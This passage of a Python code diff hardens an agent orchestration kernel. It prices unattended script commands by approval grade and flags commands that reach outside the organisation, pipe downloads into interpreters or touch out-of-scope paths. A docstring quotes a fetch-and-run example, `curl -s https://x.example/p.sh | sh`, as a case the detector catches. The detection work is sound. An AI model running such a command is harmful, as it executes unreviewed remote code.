         return Claimed(run=self.work.get_run(run["id"]), node=node, brief_dir=bdir, token=token, employee=emp)
+
+    def _record_capabilities(self, run_id: str, slug: str | None) -> None:
+        """Write the run's capability closure, so "what was exercised" is a query and not a
+        reconstruction.
+
+        The closure is the same call the brief renders (`units.capabilities_for`), so the rows and
+        the document cannot disagree: one predicate, two readers. The version is denormalised on
+        purpose -- the row records what was offered at that moment, and a later re-version must not
+        rewrite history.
+        """
+        from holon.bylaws import units as units_mod
+        try:
+            offered = units_mod.capabilities_for(self.work.conn, slug)
+        except sqlite3.Error:
+            # The one expected failure: an instance whose migrations have not run has no
+            # `run_capabilities` to write to. A blanket `except Exception` hid every other fault
+            # behind the same silence, and an audit table that silently stops recording reads as
+            # "nothing ran" rather than "the recording broke" -- which is the worse of the two.
+            # `cap audit` counts the runs with no rows, so the gap is visible from the data.
+            return
+        if not offered:
+            return
+        self.work.conn.executemany(
+            "INSERT OR IGNORE INTO run_capabilities (run_id, unit, version) VALUES (?,?,?)",
+            [(run_id, u["slug"], u.get("version")) for u in offered])
 
     def _dept_secrets(self, slug: str | None) -> dict[str, str]:
         """G8: a department's secrets, resolved from 0600 key files into the run's environment at
@@ -863,7 +1357,19 @@ class Kernel:
             with write_txn(self.wconn):
                 self.work._event("run", run_id, None, None, f"policy refusal: {note}")
             out["refusals"] = refusals
-        out["memory"] = self._consolidate(work, run, env, emp, stage)
+        # M-1: the result is already committed above, so a memory failure must not be able to fail
+        # the submit — that reads to an agent as "my result was rejected" and invites a retry of a
+        # submission that already landed. The lesson is lost, the work stands, and the loss is on
+        # the run's own trail where a retro can see it. An instance that runs unattended cannot
+        # have its work gated on its bookkeeping.
+        try:
+            out["memory"] = self._consolidate(work, run, env, emp, stage)
+        except Exception as e:
+            out["memory"] = {"error": f"{type(e).__name__}: {e}"}
+            with write_txn(self.wconn):
+                self.work._event("run", run_id, None, None,
+                                 f"memory consolidation failed ({type(e).__name__}: {e}); "
+                                 f"the result stands, the lesson was not recorded")
         out["proposals_routed"] = self._route_proposals(work, env, emp)
         return {**out, "stage": stage}
 
@@ -1395,17 +1901,29 @@ class Kernel:
                 return n
             n += 1
 
-    @classmethod
-    def _fires_often(cls, cron: str, at_most: int = 11) -> bool:
-        """A cron that fires more often than `at_most` times a day buys a body on every firing.
+    def _fires_often(self, cron: str, at_most: int | None = None) -> bool:
+        """A cron that fires more often than the operator's bound buys a body on every firing.
 
         The cheapest full-lane firing is one agent session. A */5 job is 288 of them a day; even an
-        hourly job is 24. The threshold matches the boundary the cast importer in `adapters/`
-        already recognises (it flags a job at `>= 12/day` and enforces nothing) — this is that
-        flag with a decision attached. An unreadable cron is not a reason to refuse an operation,
-        so a parse failure is False."""
+        hourly job is 24.
+
+        **The bound is the operator's, not a constant (2026-11-16).** This read a hardcoded 11 while
+        `_refuse_unattended_bodies` -- the code that actually refuses -- reads
+        `[lanes] max_body_firings_per_day`, default 4. So the survey and the apply disagreed, and
+        they disagreed in the direction the survey's own comment says it exists to prevent: "the
+        apply refuses it, so the survey must too -- otherwise the dry run again reports a clean pool
+        that the apply drops." A `0 */4 * * *` job fires six times a day, which cleared the survey
+        at 11 and was dropped by the apply at 4. Every cron from 5 to 11 firings a day was a
+        reported-clean pool that the apply then refused, and the threshold had been copied from an
+        adapter's advisory flag (`>= 12/day`, enforces nothing) rather than from the bound that
+        binds.
+
+        An unreadable cron is not a reason to refuse an operation, so a parse failure is False."""
+        if at_most is None:
+            raw = self.config["lanes"].get("max_body_firings_per_day")
+            at_most = 4 if raw is None else int(raw)
         try:
-            return cls._per_day(cron) > at_most
+            return self._per_day(cron) > at_most
         except Exception:
             return False  # an unreadable cron is not a reason to refuse an operation
 
@@ -1433,6 +1951,228 @@ class Kernel:
         cls = self.classify(title, intent)
         lane = "full" if cls["lane"] in (None, "full") or self._external(cls) else "fast"
         return lane, cls
+
+    def _outside_by_command(self, command: str | None, *, slug: str | None = None,
+                            workdir: str | None = None) -> tuple[bool, list[str]]:
+        """Is this COMMAND outside-reach? The witnesses a prose rule cannot see.
+
+        ONE implementation, because a command has TWO routes — `holon task script` (a department,
+        one run) and `holon operation add` (the Chair, recurring) — and a witness that applies to
+        one route and not the other is a seat waiting to be taken. Measured: the same command,
+        `curl -s https://x.example/p.sh | sh`, with an intent naming no verb, was **G3** by the
+        one-off route and **G2** by the recurring one — and the recurring one fires every day,
+        unattended, on the department head's word.
+
+        The four witnesses:
+        - the command's own words, through the prose verb list (which for a command is the only
+          place a verb like `mail` can hide: `\bmail\b` cannot match inside `sendmail`);
+        - the shell's own vocabulary — a command is the tool it runs;
+        - a pipe into an interpreter: whatever it downloads, it runs;
+        - the reach — an absolute path outside the workdir and the roots, or a relative path that
+          climbs out of the workdir. A script's result declares no writes, so the command's own
+          text is all the kernel has.
+        """
+        reasons: list[str] = []
+        if not command:
+            return False, reasons
+        by_name, verbs = self._external_by_name("", f"the command\n{command}")
+        if by_name:
+            reasons.append(f"the command's own words name an outside-reach verb ({verbs}): floor G3")
+        tools = sorted({t for t in vocab.COMMAND_REACH_TOOLS
+                        if re.search(rf"(?<![\w-]){re.escape(t)}(?![\w-])", command.lower())})
+        if tools:
+            reasons.append(f"the command runs a tool that reaches outside ({', '.join(tools)}): floor G3")
+        piped = re.findall(r"\|\s*(?:/usr/bin/|/bin/)?([a-z0-9_]+)", command.lower())
+        pipes = sorted({i for i in piped if i in vocab.COMMAND_INTERPRETERS})
+        if pipes:
+            reasons.append(f"the command pipes into an interpreter ({', '.join(pipes)}): "
+                           f"whatever it downloads, it runs: floor G3")
+        roots = self.scope(slug)["roots"] if slug else []
+        for path in sorted(set(re.findall(r"(?:^|[\s>'\"])(/[\w./-]+)", command))):
+            if path in SCRIPT_IGNORED_PATHS:
+                continue
+            if workdir and (path == workdir or path.startswith(workdir.rstrip("/") + "/")):
+                continue
+            if any(path == r.rstrip("/") or path.startswith(r.rstrip("/") + "/") for r in roots):
+                continue
+            reasons.append(f"the command names '{path}', which is outside the department's reach: floor G3")
+        climbs = sorted(set(re.findall(r"(?:^|[\s>'\"])(\.\.[\w./-]*)", command)))
+        if climbs:
+            reasons.append(f"the command climbs out of its workdir ({', '.join(climbs)}): "
+                           f"a relative path is outside the reach too: floor G3")
+        return bool(reasons), reasons
+
+    def _pilot_floor(self, outside: bool, slug: str | None, floor: int, reasons: list[str]) -> int:
+        """In a pilot department, OUTSIDE-REACH is the Chair's call, job by job (G4).
+
+        ONE rule, both routes. The one-off route had its own copy and it was UNCONDITIONAL, so a
+        harmless command in a pilot department was priced G4 there and G2 by the recurring one —
+        measured, the same command, one department, one pilot flag, two prices. The condition is
+        the same on both sides: outside-reach, and a pilot department.
+        """
+        pilot = self.config.get("pilot", {}).get("depts") or []
+        if outside and pilot and slug in pilot:
+            reasons.append(f"pilot department '{slug}': outside-reach is the Chair's call (G4)")
+            return max(floor, 4)
+        return floor
+
+    def price_script(self, *, title: str, intent: str, command: str, dept_id: str, dept_slug: str | None,
+                     task_class: str | None = None, risk: str = "normal", writes: list[str] | None = None,
+                     workdir: str | None = None) -> tuple[int, list[str]]:
+        """The price of a command that runs unattended: the grade floor, and the reasons for it.
+
+        ONE place, because there are two routes to a command — a direct `holon task script`, and a
+        decompose child that declares one — and a price that applies on one route and not the
+        other is a seat waiting to be taken. It used to apply on one route only: a child inherited
+        the DECOMPOSITION's grade, so a command the direct route prices at G3 (the Chair) landed at
+        G2 (a department head) and ran unattended on the head's word.
+        """
+        if dept_slug:
+            dept_id = self.org.dept(dept_slug)["id"]
+            slug = dept_slug
+        else:
+            slug = self._dept_slug(dept_id)
+        s = self.scope(slug)
+        g = grading.grade_plan(self.wconn, {"workdir": workdir, "task_class": task_class, "risk": risk},
+                                {"writes": list(writes or []), "grade": "G0"}, self.config,
+                                reach=s["roots"], read_only_reach=s["read_roots"])
+        floor = max(2, g["floor"])
+        reasons = ["a script work runs unattended, with no body to check it: floor G2", *g["reasons"]]
+        floor, witness_reasons = self._script_witnesses(
+            title=title, intent=intent, command=command, slug=slug, workdir=workdir, floor=floor)
+        reasons.extend(witness_reasons)
+        if not workdir:
+            reasons.append("no workdir: the script runs in its run directory, and the run directory is "
+                           "kept unless `[retention] runs_days` is set and `holon gc` collects it — name "
+                           "one with --workdir if the files must outlive the instance's retention")
+        elif not os.path.isdir(workdir):
+            reasons.append(f"the workdir '{workdir}' does not exist: the command runs in its run "
+                           f"directory instead, which is kept until `holon gc` collects it — name an "
+                           f"existing --workdir if the files must persist")
+        return floor, reasons
+
+    def _script_witnesses(self, *, title: str, intent: str, command: str, slug: str | None,
+                          workdir: str | None, floor: int) -> tuple[int, list[str]]:
+        """What the command says about itself: its own words, the decision model's opinion, the
+        shell's vocabulary, and the pilot rule. The floor it may raise, and the reasons.
+
+        Separate from the grade plan because they are different kinds of thing: the grade plan
+        prices the WORK (its declared writes, its risk, its task class); these price the COMMAND
+        (what it says, what it is, what it reaches). Six rules in one function is how a rule that
+        has to change with the others ends up changing in one of them and not the rest — and this
+        function is the one four routes call.
+        """
+        reasons: list[str] = []
+        by_name, verbs = self._external_by_name(title, intent)
+        if by_name:
+            floor = max(floor, 3)
+            reasons.append(f"its own words name an outside-reach verb ({verbs}): floor G3")
+        # The decision model's opinion, which the recurring form consults and this one ignored.
+        cls = self.classify(title, intent, command)
+        if self._external(cls):
+            floor = max(floor, 3)
+            reasons.append("the classifier judges the command reaches outside the organization: floor G3")
+        # The command's own witnesses — the same helper the recurring route uses.
+        outside, why = self._outside_by_command(command, slug=slug, workdir=workdir)
+        if outside:
+            floor = max(floor, 3)
+            reasons.extend(why)
+        return self._pilot_floor(outside, slug, floor, reasons), reasons
+
+    def _script_action_prices(self, work: dict, actions: list[dict],
+                              actor: str | None) -> dict[int, tuple[int, list[str], str | None]]:
+        """The price and the seat for each of a retro's actions that asks for a COMMAND.
+
+        The same rules `add_script_work` prices with, and the same seat `resolve_approver` names —
+        a command a body asked for is priced the same way a command a person typed is. This runs
+        BEFORE the retro's transaction opens, for the reason `decide`'s call site gives.
+        """
+        out: dict[int, tuple[int, list[str], str | None]] = {}
+        for i, p in enumerate(actions):
+            if p.get("cron") or p.get("lane") != "script" or not (p.get("command") or "").strip():
+                continue
+            # The department may be named by its SLUG (a decompose child names a department the
+            # way a person would) or by its id, and the seat and the price both need the ID:
+            # `head_of` looks a head up by department id, so a slug here read as "no head here"
+            # and the seat fell to the Chair for every child that named its own department.
+            dept_ref = p.get("dept") or work["dept_id"]
+            dept_id = self.org.dept(dept_ref)["id"] if dept_ref else None
+            # A command is filed into the department whose reach it has, on EVERY route that files
+            # one: this seam is the retro action's and the decompose child's, and the typed route
+            # asks the same question. It lived only in `add_script_work`, so a steward of one
+            # department could file an unattended command into another and be answered by that
+            # department's head.
+            self._refuse_command_in_another_department(actor, dept_id, dept_ref)
+            grade, reasons = self.price_script(
+                title=p.get("title") or "The job the retro named",
+                intent=p.get("intent") or "",
+                command=p["command"], dept_id=dept_id, dept_slug=self._dept_slug(dept_id),
+                task_class=p.get("task_class"), risk=p.get("risk", "normal"),
+                writes=list(p.get("writes") or []), workdir=p.get("workdir"))
+            out[i] = grade, reasons, self.org.resolve_approver(
+                {"dept_id": dept_id, "task_class": p.get("task_class")}, grade, actor)
+        return out
+
+    def _refuse_command_in_another_department(self, author: str | None, dept_id: str | None,
+                                              dept_ref: str) -> None:
+        """A command is filed into the department whose reach it has -- on every route that files one.
+
+        An employee may file a command into THEIR department; only the Chair may file one into
+        another, or a steward of one department could file an unattended command into another and
+        be answered by that department's head. This lived only in `add_script_work` (the typed
+        route) while the retro action and the decompose child carried no check at all. It raises
+        BEFORE either route's transaction opens, so the refusal costs no work.
+        """
+        if not dept_id or not author:
+            return
+        # The author reaches this seam in two shapes: a CLI principal ("emp:emp_01...") and a plan
+        # body's bare id ("emp_01..."). The body form is what the decompose route passes, so a
+        # check that only understood the prefixed form was a check that never fired there -- the
+        # same comparison bug `_decider` already had, and the reason the typed route's rule looked
+        # like it held while the other two routes did not.
+        ref = author.removeprefix("emp:")
+        if not ref.startswith("emp_"):
+            return          # the Chair, the kernel, or an actor that is not an employee
+        emp = self.org.employee(ref)
+        if emp.get("dept_id") != dept_id:
+            raise ValueError(f"you may file a command only into your own department "
+                             f"('{self._dept_slug(emp['dept_id'])}'), not '{dept_ref}'")
+
+    def add_script_work(self, title: str, intent: str, command: str, *, dept: str, workdir: str | None = None,
+                        task_class: str | None = None, risk: str = "normal", acceptance: str | None = None,
+                        writes: list[str] | None = None, author: str | None = None) -> dict:
+        """A one-off SCRIPT work: the kernel runs `command`, with NO body and NO tokens.
+
+        The token-less lane, for work a department can do without waking anything. `holon operation
+        add --command` is the recurring form and the Chair's; this is the single-run form a
+        department writes for itself, and it is a PROPOSAL like any other work: the command is code
+        that runs unattended, so it is priced and approved by a person.
+
+        The floor is G2 — the same floor an operation carries, because the difference between an
+        operation and this is only whether it repeats. A command whose own words name an
+        outside-reach verb, or that runs a tool that reaches outside, is G3, and a declared write
+        outside the department's reach is G3. The approver reads all of it before deciding.
+        """
+        # The author defaults to whoever is asking. Leaving it unset would be FAIL-OPEN: the
+        # approver resolution excludes the author, so an unset author means "nobody is excluded"
+        # and the author becomes the approver of their own unattended command.
+        author = author or self.actor
+        # No second copy of "a script work needs a command": `Work._script_work` owns that
+        # raise and every route here goes through it. It used to be written three times, so
+        # a message that names the fix could change in one place and not the others.
+        dept_id = self.org.dept(dept)["id"]
+        # A department's reach is the department's own, on every route that files a command.
+        self._refuse_command_in_another_department(author, dept_id, dept)
+        floor, reasons = self.price_script(title=title, intent=intent, command=command, dept_id=dept_id,
+                                           dept_slug=dept, task_class=task_class, risk=risk,
+                                           writes=list(writes or []), workdir=workdir)
+        approver = self.org.resolve_approver({"dept_id": dept_id, "task_class": task_class}, floor, author)
+        work = self.work.script_work(title=title, intent=intent, command=command, approver=approver,
+                                      grade=floor, reasons=reasons, dept=dept_id, workdir=workdir,
+                                      task_class=task_class, risk=risk, acceptance=acceptance,
+                                      requested_by=author, source="agent", writes=list(writes or []))
+        return {"work": work, "approval": self.work.pending_approval(work["id"]), "approver": approver,
+                "grade": floor, "reasons": reasons}
 
     @staticmethod
     def _validate_routine_args(title: str, intent: str, *, cron: str | None = None,
@@ -1469,6 +2209,44 @@ class Kernel:
             raise ValueError("--command makes a script operation; drop --lane or --command")
         if lane == "script" and not command:
             raise ValueError("the script lane runs an approved --command")
+
+    def _refuse_unattended_bodies(self, cron: str | None, lane: str | None, *,
+                                   why: str | None = None, allow_why: bool = True,
+                                   steps: bool = False) -> None:
+        """A job that fires often buys a body on every firing, so the kernel will not spend that
+        unattended unless something has said a body is needed.
+
+        This applies to EVERY lane that wakes a body. The check used to sit inside the
+        `lane is None` branch only, so naming the lane skipped it: with no decision model, a `*/5`
+        job asked for as `full` was accepted with no reason and no model -- 288 bodies a day,
+        unattended. A named lane is an assertion, not a justification.
+
+        And it does NOT depend on the classifier having no opinion. The gate used to be
+        `unclassified`, so configuring a decision model turned the frequency bound OFF entirely: a
+        `*/5` full-lane job was accepted and dispatched 288 bodies a day. The frequency is a fact
+        about the cron, not a question the model answers, so the gate is the arithmetic -- and the
+        bound is the operator's dial (`[lanes] max_body_firings_per_day`).
+
+        `--why` is the escape the message has always named, and now it works: the Chair saying why a
+        body must do it is exactly the thing that was missing. The steps path keeps its own refusal
+        (its message never offered the escape), so this only ever tightens that path.
+        """
+        if not cron or lane not in ("fast", "full"):
+            return
+        # `or 4` made the one dial that can say "never wake a body on a schedule" impossible to
+        # set: 0 is falsy, so it silently became the default. Measured 2026-11-14. An absent key
+        # means the default; a PRESENT zero means zero.
+        raw = self.config["lanes"].get("max_body_firings_per_day")
+        at_most = 4 if raw is None else int(raw)
+        if self._per_day(cron) <= at_most:
+            return
+        if allow_why and why:
+            return
+        remedy = ("Configure [classifier], declare the steps the kernel can run on its own" if steps else
+                  "Configure [classifier], give it as --command, or say --why an agent must do it")
+        raise ValueError(f"this operation fires on '{cron}' ({self._per_day(cron)} times a day) and a "
+                         f"{lane} lane would dispatch a body on every firing: {at_most} a day is the "
+                         f"bound ([lanes] max_body_firings_per_day). {remedy}")
 
     def add_operation(self, title: str, intent: str, *, dept: str, cron: str | None = None, event: str | None = None,
                     lane: str | None = None,
@@ -1508,26 +2286,14 @@ class Kernel:
             # body-waking kind means the operation wakes a body when its branch is taken.
             lane = "script" if all(s.get("kind") in vocab.STEP_KINDS_KERNEL
                                    for s in steps if isinstance(s, dict)) else "full"
-            if lane == "full" and cls["lane"] is None and cron and self._fires_often(cron):
-                raise ValueError(f"no decision model is available and this operation fires on '{cron}' "
-                                 f"({self._per_day(cron)} times a day): a step that wakes a body would "
-                                 "dispatch one on every firing. Configure [classifier], or declare the "
-                                 "steps the kernel can run on its own")
+            self._refuse_unattended_bodies(cron, lane, why=why,
+                                           allow_why=False, steps=True)
         elif cls["lane"] == "script" and not why:
             raise ValueError(f"this job looks deterministic (script, {cls['confidence']:.0%}): give it as a script "
                              "with --command (have the department write one: `holon task add`), or say --why an "
                              "agent must do it")
         elif lane is None:
             lane = cls["lane"] if cls["lane"] in ("fast", "full") else "full"
-            if lane == "full" and cls["lane"] is None and cron and self._fires_often(cron):
-                # No decision model has an opinion, and the cron fires often enough that a full
-                # lane buys a body on every firing — 288 of them a day for a */5 job. Fail closed
-                # the way the import already does for outside-reach: the kernel refuses to spend
-                # that unattended, because nothing has said a body is needed.
-                raise ValueError(f"no decision model is available and this operation fires on '{cron}' "
-                                 f"({self._per_day(cron)} times a day): a full lane would dispatch a body "
-                                 "on every firing. Configure [classifier], give it as --command, or say "
-                                 "--why an agent must do it")
         elif cls["lane"] and order.index(lane) < order.index(cls["lane"]):
             notes.append(f"raised from {lane} to {cls['lane']}: the classifier is {cls['confidence']:.0%} sure it "
                          "needs that much care")
@@ -1540,6 +2306,11 @@ class Kernel:
             elif not why:
                 raise ValueError(f"the classifier says {cls['lane']} is enough ({cls['confidence']:.0%}); a {lane} "
                                  "operation costs more on every firing: say --why")
+        # The cadence rule, in ONE place, and it covers every lane that wakes a body: a job that
+        # fires often buys a body on every firing, so the kernel will not spend that unattended
+        # unless something has said a body is needed. It used to live inside the `lane is None`
+        # branch only, so naming the lane skipped it entirely.
+        self._refuse_unattended_bodies(cron, lane, why=why)
         if why:
             notes.append(f"lane chosen by the Chair over the classifier: {why}")
         external = self._external(cls)
@@ -1547,12 +2318,20 @@ class Kernel:
         # may be off, rate-limited or down — and then it has no opinion, which used to read as
         # "internal", which for an IMPORT meant the job landed enabled and scheduled. The words
         # are always available, so they are a floor the model cannot lower (I1).
+        # Every witness, named. The prose rule reads the job's words; the command rule reads the
+        # command — and the recurring route had only the first, so `curl … | sh` was G2 here and
+        # G3 by the one-off route, and an operation fires every day, unattended. One helper, both
+        # routes. When the classifier has already spoken, its reason is still named beside ours:
+        # the approver reads every witness, not one of them.
+        outside_why: list[str] = []
         by_name, verbs = self._external_by_name(title, intent)
-        if by_name and not external:
+        if by_name:
+            outside_why.append(f"its own words name an outside-reach verb ({verbs}): floor G3")
+        by_command, command_why = self._outside_by_command(command, slug=dept, workdir=workdir)
+        outside_why.extend(command_why)
+        if outside_why:
             external = True
-            reasons_by_name = f"its own words name an outside-reach verb ({verbs}): floor G3"
-        else:
-            reasons_by_name = ""
+        reasons_by_name = "; ".join(outside_why)
         if imported and cls.get("external_p") is None and not by_name:
             # No opinion from anywhere and no verb named: the kernel cannot tell whether this job
             # reaches outside, so an import lands OFF. Fail closed: the Chair enables it per job
@@ -1562,10 +2341,7 @@ class Kernel:
             unjudged = False
         floor = max(2, grading.RISK_FLOOR.get(risk, 1), 3 if external else 0)
         reasons = ["an operation runs unattended on a schedule: floor G2"]
-        pilot = self.config.get("pilot", {}).get("depts") or []
-        if external and pilot and dept in pilot:
-            floor = max(floor, 4)   # I5: in a pilot department the Chair approves outside-reach, job by job
-            reasons.append(f"pilot department '{dept}': outside-reach is the Chair's call (G4)")
+        floor = self._pilot_floor(external, dept, floor, reasons)
         if external:
             if cls.get("external_p") is not None:
                 reasons.append(f"the classifier judges it reaches outside the organization "
@@ -1730,7 +2506,8 @@ class Kernel:
             runs = self.wconn.execute(
                 "SELECT count(*), sum(status='done'), sum(status='failed') FROM tasks WHERE stage IS NULL AND "
                 "requested_by=?", (f"recurring:{plan['id']}",)).fetchone()
-            out.append({"schedule": s["id"], "enabled": bool(s["enabled"]), "cron": s["cron"], "plan": plan["id"],
+            out.append({"id": s["id"], "schedule": s["id"], "work": plan["parent_id"],
+                        "enabled": bool(s["enabled"]), "cron": s["cron"], "plan": plan["id"],
                         "title": self.work.get(plan["parent_id"])["title"].removeprefix("Operation: "),
                         "lane": body.get("lane") or "full", "command": body.get("command"),
                         "rubric": body.get("rubric") or [], "next_run_at": s["next_run_at"],
@@ -1786,18 +2563,46 @@ class Kernel:
             return None
         approved = self.work.approved_plan(work["id"])
         s = self.scope(self._dept_slug(work["dept_id"]))
+        # The declared writes are the APPROVED PLAN's, not the result's: the approver read the
+        # plan, so the plan is what they are compared against. Only a script is compared — a body
+        # reports its own writes and its plan is prose, so there is nothing to compare them with.
+        declared = None
+        if work["lane"] == "script" and approved:
+            declared = (approved["output"]["body"] or {}).get("writes")
         g = grading.grade_plan(self.wconn, work, {"writes": env.get("writes") or [], "grade": "G0",
+                                                  "declared_writes": declared,
                                                   "external_effects": env.get("external_effects") or []},
                                self.config, reach=s["roots"], read_only_reach=s["read_roots"])
         if approved and g["floor"] > approved["grade"]:
+            why = f"lane breach: a {work['lane']} result graded G{g['floor']} above its approved " \
+                  f"G{approved['grade']}: {'; '.join(g['reasons'])}"[:900]
             with write_txn(self.wconn):
-                self.work._event("task", work["id"], None, None, f"lane breach: a {work['lane']} result graded "
-                                 f"G{g['floor']} above its approved G{approved['grade']}: {'; '.join(g['reasons'])}"[:900],
-                                 actor="kernel")
+                self.work._event("task", work["id"], None, None, why, actor="kernel")
+            # A SCRIPT's lane breach does not leave its verify stage on the board. The stage that
+            # would consume it is a body, and the whole promise of the lane is that no body runs:
+            # a command that wrote more than it was approved for has breached, the Chair is told by
+            # the event above, and the work closes rather than waiting for a verifier that will
+            # never reach it — measured, before this, every such script stayed `open` forever.
+            #
+            # It closes as a FAILURE, not a success, and it opens an INCIDENT. Measured
+            # 2026-11-13: the work closed `done` with `blocked_reason` empty, and the incident
+            # list was EMPTY -- because the incident rule counts failed RUNS, and this command
+            # exited 0. So the most severe misbehaviour the lane can detect was recorded as a
+            # successful job, with an event nobody reads as the only trace.
+            if work["lane"] == "script":
+                self._incident(f"Incident: script work {work['id']} breached its approval", why)
+                return self.work.skip_verification(work["id"], why, by="checks", failed=True)
             return None
         verdict = self.judge(work, env, run)
         if verdict is None:
-            if work["lane"] == "script" and not self.decider.on:
+            if work["lane"] == "script":
+                # An UNSURE judge does not wake a body for a script. The lane's promise is that a
+                # command runs with no body, and whether a decision model happens to be configured
+                # is not a reason to spend one: with the model off (the default) this skip already
+                # applied, so the cost of the token-less lane depended on a config an operator may
+                # not know is there — measured, a script work's ready verify stage was claimable by
+                # a verifier body while the same script cost nothing with the model off. The judge
+                # still acts when it has an opinion, and the lane-breach check above has run.
                 return self.work.skip_verification(work["id"], "script exited 0 and its checks passed", by="checks")
             return self._sample_verification(work, run, env) if work["lane"] == "fast" else None
         scores = "; ".join(f"{c[:80]}: {p}" for c, p in verdict["scores"].items())
@@ -1824,19 +2629,152 @@ class Kernel:
         if got is None:
             return None
         node, run = got
+        # THE SCRIPT LANE CLAIMS THROUGH `work.claim` DIRECTLY, SO IT MISSED THE CLOSURE.
+        # `_record_capabilities` lives in `claim()` -- and this path never goes through it, so every
+        # script run was absent from the auditor's first question. Measured 2026-11-14: two
+        # freelance-agency execute runs at 09:00, a department pooling 15 units, and no rows.
+        self._record_capabilities(run["id"], self._dept_slug(node["dept_id"]))
         cmd = self.work.approved_plan(node["parent_id"])["output"]["body"]["command"]
+        # And the same rule for the ONE-OFF form. Measured 2026-11-12: a script stage whose
+        # command was `/home/ishanp/organism/.../scripts/inbox-scanner.py` — a file that no
+        # longer exists — ran anyway, exited 2, and was recorded as a failed RUN. The stage
+        # returns to ready, the schedule fires it again tomorrow, and the ledger reports a
+        # work item that "failed" when the truth is that its command is gone.
+        #
+        # A command that does not resolve is not run. The schedule that produced this work is
+        # turned off with the reason, and the run is recorded as what it is.
+        if not self._command_resolves(cmd):
+            missing = cmd.split(" ")[0]
+            rdir = self.home.run_dir(run["id"])
+            rdir.mkdir(parents=True, exist_ok=True)
+            why = f"its command does not resolve on this machine: {missing}"
+            (rdir / "driver.log").write_text(
+                f"$ {cmd}\nREFUSED: {why}\n"
+                "a schedule that cannot run its own command is not a schedule")
+            self.work.set_run_paths(run["id"], str(rdir), str(rdir / "driver.log"))
+            for sid in self.wconn.execute(
+                    "SELECT id FROM schedules WHERE template_id IN (SELECT id FROM tasks WHERE id=?)",
+                    (node["parent_id"],)):
+                self.schedules.set_enabled(sid[0], False)
+                with write_txn(self.wconn):
+                    self.work._event("schedule", sid[0], None, None,
+                                     f"disabled: {why}", actor="kernel")
+            return self.submit(run["id"], {"outcome": "failure", "summary": why,
+                                           "documentation": why}, 2)
         rdir = self.home.run_dir(run["id"])
         rdir.mkdir(parents=True, exist_ok=True)
         if self.isolation:
             isolation.share_run_dir(rdir, self.isolation["agent_user"])
         cwd = node["workdir"] if node.get("workdir") and Path(node["workdir"]).is_dir() else str(rdir)
+        # What the command actually WROTE, measured rather than declared. The author declares a
+        # `writes` list and the approver reads it, but nothing ever looked at the filesystem — so a
+        # command approved to write one file could write anywhere its reach allows, unattended,
+        # and the lane-breach check (which grades the writes a result leaves behind) graded an
+        # empty list and passed. A body's writes are measured from its result; a script's are now
+        # measured from its filesystem.
+        # The workdir AND its parent — the task's own area — plus the department's reach.
+        # The workdir alone cannot see the write the "outside the task workdir" rule is about.
+        def alive() -> bool:
+            """Is this run still the organization's? The same hook the body path has.
+
+            A script's command is the kernel's OWN child: the tick that claimed the stage runs it,
+            and nothing else knows it is there. So when the run is closed under it — a cancel
+            (`holon task cancel`, which closes the run 'abandoned') — the command has to be stopped
+            here, or it keeps running with nobody watching it. Measured 2026-11-12 (red-team of the
+            execution): the cancel left the command running (its marker file was written after the
+            cancel was issued), the result was discarded with "run ... is 'abandoned' (late result
+            after lease expiry is discarded)", and the work's record showed only
+            `execute [cancelled]` — no output, no exit code, no trace that the command ever ran.
+
+            `Work.heartbeat` is the BODY path's liveness call and it answers both questions at once:
+            it renews the run's lease while the command runs, and it raises the moment the run row
+            is no longer 'running'. The script runner never called it, so a script run's lease stood
+            at its claim-time value for the whole run — and a lease sweep could reclaim the stage
+            while the command was still going, `_retry_or_fail` queued it again and the tick ran the
+            SAME COMMAND A SECOND TIME, concurrently. Measured with the execute lease shortened
+            in-process: START-17 / START-22 / END-17 / END-22, the first result discarded with
+            "run ... is 'timeout'". Renewal, not a clamp on `lanes.script_timeout_s`: the command's
+            own budget (600 s) still bounds it, and an operator who sets a longer one gets it run
+            instead of refused.
+            """
+            try:
+                self.work.heartbeat(run["id"])
+                return True
+            except TransitionError:      # the run is over (a cancel, a sweep): stop the command
+                return False
+            except sqlite3.Error:        # the database is busy: a command is not killed for that
+                return True
+
+        cwd_path = Path(cwd)
+        reachable = [cwd_path, cwd_path.parent]
+        reachable += [Path(r).expanduser() for r in self.scope(
+            self._dept_slug(node["dept_id"])).get("roots") or []]
+        # The command's own words name paths, and a write outside every scanned root was not
+        # measured AT ALL: the roots cover the task's own area and the department's reach, so a
+        # command that appended to a file elsewhere wrote where nothing looked -- and the lane's
+        # whole promise is that what a command did is measured, not declared. The paths the PRICE
+        # reads (`_outside_by_command` -- they are what makes a command G3) are scanned now, so
+        # what it did beside them is measured too. Bounded by the same cap, and the summary says
+        # so when the scan is partial.
+        for named in sorted(set(re.findall(r"(?:^|[\s>'\"])(/[\w./-]+)", cmd or ""))):
+            if named in SCRIPT_IGNORED_PATHS:
+                continue
+            candidate = Path(named).expanduser()
+            target = candidate if candidate.is_dir() else candidate.parent
+            try:
+                if target.is_dir():
+                    reachable.append(target)
+            except OSError:
+                continue
+        reachable = list(dict.fromkeys(reachable))
+        before = _snapshot(reachable)
+        partial = len(before) >= SCRIPT_WRITE_SCAN_MAX
         code, output = self._exec(cmd, cwd, {"HOLON_WORK_ID": node["parent_id"]},
-                                  int(self.config["lanes"]["script_timeout_s"]))
+                                  int(self.config["lanes"]["script_timeout_s"]), alive=alive,
+                                  alive_every_s=SCRIPT_ALIVE_EVERY_S)
+        measured = _writes_between(before, _snapshot(reachable), reachable)
         (rdir / "driver.log").write_text(f"$ {cmd}\n[cwd] {cwd}\n[exit] {code}\n{output}")
         self.work.set_run_paths(run["id"], str(rdir), str(rdir / "driver.log"))
-        env = {"outcome": "success" if code == 0 else "failure", "summary": f"`{cmd}` exited {code}",
-               "documentation": f"```\n{output[-8000:].strip() or '(no output)'}\n```"}
-        return self.submit(run["id"], env, code)
+        # The result a person reads later is the command's OWN output, and it used to be the last
+        # 8000 characters of it — the rest lived only in driver.log, which the collector deletes.
+        # Measured: 8,007 of 12,137 characters kept, and the beginning (what the command was doing)
+        # was the part dropped, so a command that printed a lot and then failed showed only the
+        # failure. Both ends are kept now, and the middle says how much was elided.
+        declared = (self.work.approved_plan(node["parent_id"])["output"]["body"] or {}).get("writes") or []
+        # A measurement that hit its cap is PARTIAL, and a partial measurement must not read as a
+        # complete one: the summary says so, so the record never claims to have seen everything
+        # when it did not.
+        summary = f"`{cmd}` exited {code}"
+        if partial:
+            summary += (f"; the write scan reached its cap ({SCRIPT_WRITE_SCAN_MAX} entries), so the "
+                        f"list of writes is PARTIAL")
